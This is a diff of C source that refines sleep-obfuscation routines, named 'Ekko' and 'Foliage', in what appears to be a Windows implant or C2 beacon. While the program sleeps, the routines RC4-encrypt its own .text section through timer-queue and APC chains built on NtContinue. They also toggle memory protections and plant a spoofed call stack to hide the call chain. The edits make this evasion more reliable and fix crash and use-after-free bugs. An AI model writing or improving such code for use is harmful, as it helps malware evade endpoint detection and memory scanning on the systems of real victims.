@@ -75,85 +75,113 @@ static VOID InitSleepCipherChain(
     chain->ProtRX.R9  = (DWORD64)(ULONG_PTR)protVal;
 }
 
-/** @brief Timer 回调函数：触发指定内核事件以同步上下文捕获或唤醒主线程 */
-static VOID NTAPI EventSet(PVOID Parameter, BOOLEAN TimerOrWaitFired) {
+typedef struct _EKKO_CAPTURE_CTX {
+    PCONTEXT OutCtx;
+    HANDLE   EvtReady;
+} EKKO_CAPTURE_CTX;
+
+/** @brief 同步捕获当前计时器线程上下文并在完成后置位事件（避免固定延时竞态） */
+static VOID NTAPI CaptureContextCallback(PVOID Parameter, BOOLEAN TimerOrWaitFired) {
     (VOID)TimerOrWaitFired;
-    CHARON_NT(NtSetEvent)(Parameter, NULL);
+    EKKO_CAPTURE_CTX* cap = (EKKO_CAPTURE_CTX*)Parameter;
+    if (cap && cap->OutCtx && cap->EvtReady) {
+        API.RtlCaptureContext(cap->OutCtx);
+        API.NtSetEvent(cap->EvtReady, NULL);
+    }
 }
 
-/** @brief Ekko 策略：通过 TimerQueue + RtlCaptureContext + NtContinue 执行加密休眠 */
-static VOID SleepObfEkko(DWORD time) {
+/**
+ * @brief Ekko 策略：通过 TimerQueue + 同步上下文捕获 + NtContinue 执行加密休眠
+ *
+ * @note 依赖主映像 .text 期间无其他并发执行线程，且依赖计时器线程回调栈布局（OriginCtx.Rsp -= 8）。
+ */
+static bool SleepObfEkko(DWORD time) {
     HANDLE hTimerQueue = NULL;
-    HANDLE EvtWait     = NULL;
-    HANDLE EvtAwake    = NULL;
+    HANDLE EvtCtxReady = NULL;
+    HANDLE EvtAwake = NULL;
+    bool   ok = false;
 
     if (!NT_SUCCESS(API.RtlCreateTimerQueue(&hTimerQueue))) {
-        return;
+        return false;
     }
 
-    if (NT_SUCCESS(CHARON_NT(NtCreateEvent)(&EvtWait, 0x1F0003, NULL, NotificationEvent, FALSE)) &&
+    if (NT_SUCCESS(CHARON_NT(NtCreateEvent)(&EvtCtxReady, 0x1F0003, NULL, NotificationEvent, FALSE)) &&
         NT_SUCCESS(CHARON_NT(NtCreateEvent)(&EvtAwake, 0x1F0003, NULL, NotificationEvent, FALSE))) {
-        CONTEXT OriginCtx = { 0 };
-        HANDLE  hTimer[8] = { 0 };
+        CONTEXT          OriginCtx = { 0 };
+        HANDLE           hTimer[7] = { 0 };
+        EKKO_CAPTURE_CTX cap = { &OriginCtx, EvtCtxReady };
 
         if (NT_SUCCESS(API.RtlCreateTimer(
                 hTimerQueue,
                 &hTimer[0],
-                (WAITORTIMERCALLBACK)(PVOID)API.RtlCaptureContext,
-                &OriginCtx,
+                CaptureContextCallback,
+                &cap,
                 0,
                 0,
                 0x00000020))) {
-            API.RtlCreateTimer(hTimerQueue, &hTimer[1], EventSet, EvtWait, 50, 0, 0x0000000C);
-            API.WaitForSingleObjectEx(EvtWait, 0xFFFFFFFF, FALSE);
+            DWORD capWait = API.WaitForSingleObjectEx(EvtCtxReady, 5000, FALSE);
+            if (capWait == 0) {
+                /* 预留 x64 函数调用返回地址槽位，使 NtContinue 恢复后栈帧对齐 */
+                OriginCtx.Rsp -= 8;
 
-            /* 预留 x64 函数调用返回地址槽位，使 NtContinue 恢复后栈帧对齐 */
-            OriginCtx.Rsp -= 8;
+                DWORD   ProtVal = 0;
+                BYTE    keyBytes[16] = { 0 };
+                GenerateEphemeralKey(keyBytes);
+                USTRING key = { 16, 16, keyBytes };
+                USTRING t = { Text.size, Text.size, Text.addr };
 
-            DWORD   ProtVal      = 0;
-            BYTE    keyBytes[16] = { 0 };
-            GenerateEphemeralKey(keyBytes);
-            USTRING key = { 16, 16, keyBytes };
-            USTRING t   = { Text.size, Text.size, Text.addr };
+                SLEEP_CIPHER_CHAIN chain = { 0 };
+                InitSleepCipherChain(&chain, &OriginCtx, time, &t, &key, &ProtVal);
 
-            SLEEP_CIPHER_CHAIN chain = { 0 };
-            InitSleepCipherChain(&chain, &OriginCtx, time, &t, &key, &ProtVal);
+                /* 唤醒回调直接指向 ntdll!NtSetEvent，避免依赖主映像 .text 存根 */
+                CONTEXT Awaking = { 0 };
+                MemCopy(&Awaking, &OriginCtx, sizeof(CONTEXT));
+                Awaking.Rip = (DWORD64)(ULONG_PTR)API.NtSetEvent;
+                Awaking.Rcx = (DWORD64)(ULONG_PTR)EvtAwake;
+                Awaking.Rdx = 0;
 
-            CONTEXT Awaking = { 0 };
-            MemCopy(&Awaking, &OriginCtx, sizeof(CONTEXT));
-            Awaking.Rip = (DWORD64)(ULONG_PTR)CHARON_NT(NtSetEvent);
-            Awaking.Rcx = (DWORD64)(ULONG_PTR)EvtAwake;
-            Awaking.Rdx = 0;
+                PCONTEXT timerChain[6] = {
+                    &chain.ProtRW, &chain.Encode, &chain.ToSleep, &chain.Decode, &chain.ProtRX, &Awaking
+                };
 
-            PCONTEXT timerChain[6] = {
-                &chain.ProtRW, &chain.Encode, &chain.ToSleep, &chain.Decode, &chain.ProtRX, &Awaking
-            };
+                bool queuedAll = true;
+                for (DWORD i = 0; i < 6; i++) {
+                    if (!NT_SUCCESS(API.RtlCreateTimer(
+                            hTimerQueue,
+                            &hTimer[i + 1],
+                            (WAITORTIMERCALLBACK)(PVOID)API.NtContinue,
+                            timerChain[i],
+                            (i + 1) * 100,
+                            0,
+                            0x00000020))) {
+                        queuedAll = false;
+                        break;
+                    }
+                }
 
-            for (DWORD i = 0; i < 6; i++) {
-                API.RtlCreateTimer(
-                    hTimerQueue,
-                    &hTimer[i + 2],
-                    (WAITORTIMERCALLBACK)(PVOID)API.NtContinue,
-                    timerChain[i],
-                    (i + 1) * 100,
-                    0,
-                    0x00000020);
+                if (queuedAll) {
+                    DWORD waitTimeout = (time > 0xFFFF0000U) ? 0xFFFFFFFFU : (time + 5000U);
+                    ok = (API.WaitForSingleObjectEx(EvtAwake, waitTimeout, FALSE) == 0);
+                }
+
+                /* 删除计时器队列并等待在途回调退出后，再擦除栈上密钥并离开作用域 */
+                API.RtlDeleteTimerQueueEx(hTimerQueue, (HANDLE)(LONG_PTR)-1);
+                hTimerQueue = NULL;
+                WipeKeyBuffer(keyBytes, sizeof(keyBytes));
             }
-
-            API.WaitForSingleObjectEx(EvtAwake, 0xFFFFFFFF, FALSE);
-            WipeKeyBuffer(keyBytes, sizeof(keyBytes));
         }
     }
 
-    if (EvtWait) {
-        CHARON_NT(NtClose)(EvtWait);
+    if (hTimerQueue) {
+        API.RtlDeleteTimerQueueEx(hTimerQueue, (HANDLE)(LONG_PTR)-1);
+    }
+    if (EvtCtxReady) {
+        CHARON_NT(NtClose)(EvtCtxReady);
     }
     if (EvtAwake) {
         CHARON_NT(NtClose)(EvtAwake);
     }
-    if (hTimerQueue) {
-        API.RtlDeleteTimerQueueEx(hTimerQueue, (HANDLE)(LONG_PTR)-1);
-    }
+    return ok;
 }
 
 /** @brief 在独立栈缓冲顶部自底向上铺设 Moonwalk 合成栈帧链，返回对齐后的初始 RSP */
@@ -208,13 +236,21 @@ static DWORD64 BuildSpoofedSleepStack(PVOID stackBase, SIZE_T stackSize) {
     return sp;
 }
 
-/** @brief Foliage 策略：通过挂起工作线程 + NtQueueApcThread + NtContinue 执行加密休眠 */
-static VOID SleepObfFoliage(DWORD time) {
+/**
+ * @brief Foliage 策略：通过挂起工作线程 + NtQueueApcThread + NtContinue 执行加密休眠
+ *
+ * @note 独立申请的 apcStack 位于工作线程 TEB StackBase/StackLimit 之外（实验原型固有特征）；
+ *       仅在确认工作线程已退出后才释放 apcStack，避免 Use-After-Free。
+ */
+static bool SleepObfFoliage(DWORD time) {
     HANDLE EvtSync = NULL;
     HANDLE hThread = NULL;
+    PVOID  apcStack = NULL;
+    bool   ok = false;
+    bool   threadExited = false;
 
     if (!NT_SUCCESS(CHARON_NT(NtCreateEvent)(&EvtSync, 0x1F0003, NULL, NotificationEvent, FALSE))) {
-        return;
+        return false;
     }
 
     if (!NT_SUCCESS(CHARON_NT(NtCreateThreadEx)(
@@ -230,28 +266,30 @@ static VOID SleepObfFoliage(DWORD time) {
             0,
             NULL))) {
         CHARON_NT(NtClose)(EvtSync);
-        return;
+        return false;
     }
 
-    PVOID apcStack = MemAlloc(0x10000);
+    apcStack = MemAlloc(0x10000);
     if (!apcStack) {
+        CHARON_NT(NtTerminateThread)(hThread, 1);
+        API.WaitForSingleObjectEx(hThread, 5000, FALSE);
         CHARON_NT(NtClose)(hThread);
         CHARON_NT(NtClose)(EvtSync);
-        return;
+        return false;
     }
 
     CONTEXT OriginCtx = { 0 };
     OriginCtx.ContextFlags = CONTEXT_FULL;
+    BYTE keyBytes[16] = { 0 };
 
     if (NT_SUCCESS(CHARON_NT(NtGetContextThread)(hThread, &OriginCtx))) {
-        /* 在独立 64KB 栈缓冲上铺设 Moonwalk 合成栈帧链，避免 LdrInitializeThunk 覆写并在休眠期隐藏调用链 */
+        /* 在独立 64KB 栈缓冲上铺设 Moonwalk 合成栈帧链，避免 LdrInitializeThunk 覆写 */
         OriginCtx.Rsp = BuildSpoofedSleepStack(apcStack, 0x10000);
 
-        DWORD   ProtVal      = 0;
-        BYTE    keyBytes[16] = { 0 };
+        DWORD ProtVal = 0;
         GenerateEphemeralKey(keyBytes);
         USTRING key = { 16, 16, keyBytes };
-        USTRING t   = { Text.size, Text.size, Text.addr };
+        USTRING t = { Text.size, Text.size, Text.addr };
 
         SLEEP_CIPHER_CHAIN chain = { 0 };
         InitSleepCipherChain(&chain, &OriginCtx, time, &t, &key, &ProtVal);
@@ -261,7 +299,7 @@ static VOID SleepObfFoliage(DWORD time) {
         CtxWait.Rip = (DWORD64)(ULONG_PTR)API.NtWaitForSingleObject;
         CtxWait.Rcx = (DWORD64)(ULONG_PTR)EvtSync;
         CtxWait.Rdx = FALSE;
-        CtxWait.R8  = 0;
+        CtxWait.R8 = 0;
 
         CONTEXT CtxExit = { 0 };
         MemCopy(&CtxExit, &OriginCtx, sizeof(CONTEXT));
@@ -272,7 +310,7 @@ static VOID SleepObfFoliage(DWORD time) {
             &CtxWait, &chain.ProtRW, &chain.Encode, &chain.ToSleep, &chain.Decode, &chain.ProtRX, &CtxExit
         };
 
-        BOOLEAN queuedAll = TRUE;
+        bool queuedAll = true;
         for (DWORD i = 0; i < 7; i++) {
             if (!NT_SUCCESS(CHARON_NT(NtQueueApcThread)(
                     hThread,
@@ -280,21 +318,39 @@ static VOID SleepObfFoliage(DWORD time) {
                     apcChain[i],
                     NULL,
                     NULL))) {
-                queuedAll = FALSE;
+                queuedAll = false;
                 break;
             }
         }
 
         if (queuedAll && NT_SUCCESS(CHARON_NT(NtAlertResumeThread)(hThread, NULL))) {
-            CHARON_NT(NtSignalAndWaitForSingleObject)(EvtSync, hThread, FALSE, NULL);
+            LARGE_INTEGER timeout;
+            timeout.QuadPart = -((LONGLONG)time + 5000LL) * 10000LL;
+            NTSTATUS waitStatus = CHARON_NT(NtSignalAndWaitForSingleObject)(EvtSync, hThread, FALSE, &timeout);
+            if (waitStatus == 0) {
+                threadExited = true;
+                ok = true;
+            }
         }
-
-        WipeKeyBuffer(keyBytes, sizeof(keyBytes));
     }
 
+    if (!threadExited) {
+        CHARON_NT(NtTerminateThread)(hThread, 1);
+        if (API.WaitForSingleObjectEx(hThread, 5000, FALSE) == 0) {
+            threadExited = true;
+        }
+    }
+
+    WipeKeyBuffer(keyBytes, sizeof(keyBytes));
     CHARON_NT(NtClose)(hThread);
     CHARON_NT(NtClose)(EvtSync);
-    MemFree(&apcStack);
+
+    /* 仅确认工作线程已终止后再释放其栈缓冲，防止 Use-After-Free */
+    if (threadExited && apcStack) {
+        MemFree(&apcStack);
+    }
+
+    return ok;
 }
 
 /**
@@ -303,22 +359,22 @@ static VOID SleepObfFoliage(DWORD time) {
  * @details 先将 .text 节改为可读写并使用 SystemFunction032（RC4）加密，
  *          休眠指定毫秒后解密并恢复可执行权限，最后同步唤醒或退出。
  *
- * @param[in]  time    休眠时长（毫秒，小于 100 时直接返回）
+ * @param[in]  time    休眠时长（毫秒，小于 100 时直接返回 false）
  * @param[in]  method  睡眠混淆策略（SLEEP_OBF_EKKO | SLEEP_OBF_FOLIAGE）
+ *
+ * @return bool  休眠流程完整同步结束返回 true；参数非法或任一阶段失败返回 false
  */
-VOID SleepObf(DWORD time, SLEEP_OBF_METHOD method) {
+bool SleepObf(DWORD time, SLEEP_OBF_METHOD method) {
     if (time < 100) {
-        return;
+        return false;
     }
 
     switch (method) {
-        case SLEEP_OBF_EKKO:
-            SleepObfEkko(time);
-            break;
-        case SLEEP_OBF_FOLIAGE:
-            SleepObfFoliage(time);
-            break;
-        default:
-            break;
+    case SLEEP_OBF_EKKO:
+        return SleepObfEkko(time);
+    case SLEEP_OBF_FOLIAGE:
+        return SleepObfFoliage(time);
+    default:
+        return false;
     }
 }
